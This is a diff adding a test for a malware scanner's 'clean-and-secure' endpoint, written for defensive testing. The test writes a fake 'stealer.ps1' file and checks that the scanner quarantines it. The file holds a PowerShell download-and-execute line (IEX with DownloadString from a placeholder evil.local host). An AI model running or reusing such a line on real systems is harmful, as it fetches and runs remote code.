@@ -680,7 +680,31 @@ def test_system_process_and_link_prevention_scanner(tmp_path: Path, monkeypatch)
         )
         assert bad_kill.status_code == 400
 
-        # 4. System & Link histories + cleanup
+        # 4. Clean & Secure post-scan workflow: place a clean file + suspicious file, run clean-and-secure
+        (prot / "safe_readme.txt").write_text("Quarterly team meeting notes", encoding="utf-8")
+        (prot / "stealer.ps1").write_text(
+            "powershell -enc SQBFAFgA; IEX(New-Object Net.WebClient).DownloadString('http://evil.local/p')",
+            encoding="utf-8",
+        )
+        clean_res = client.post(
+            "/api/v1/scanner/clean-and-secure",
+            headers=hdr,
+            json={
+                "quarantine_malicious": True,
+                "terminate_flagged_processes": False,
+                "resolve_scan_alerts": True,
+                "clear_scan_clutter": False,
+            },
+        )
+        assert clean_res.status_code == 200
+        cdata = clean_res.json()
+        assert cdata["all_safe"] is True
+        assert cdata["files_verified_safe"] == 1
+        assert cdata["files_quarantined"] == 1
+        assert (prot / "safe_readme.txt").exists()
+        assert not (prot / "stealer.ps1").exists()
+
+        # 5. System & Link histories + cleanup
         assert len(client.get("/api/v1/scanner/link-history", headers=hdr).json()) == 3
         assert len(client.get("/api/v1/scanner/system-history", headers=hdr).json()) == 1
         assert client.post("/api/v1/history/cleanup", headers=hdr, json={"scope": "all"}).status_code == 200
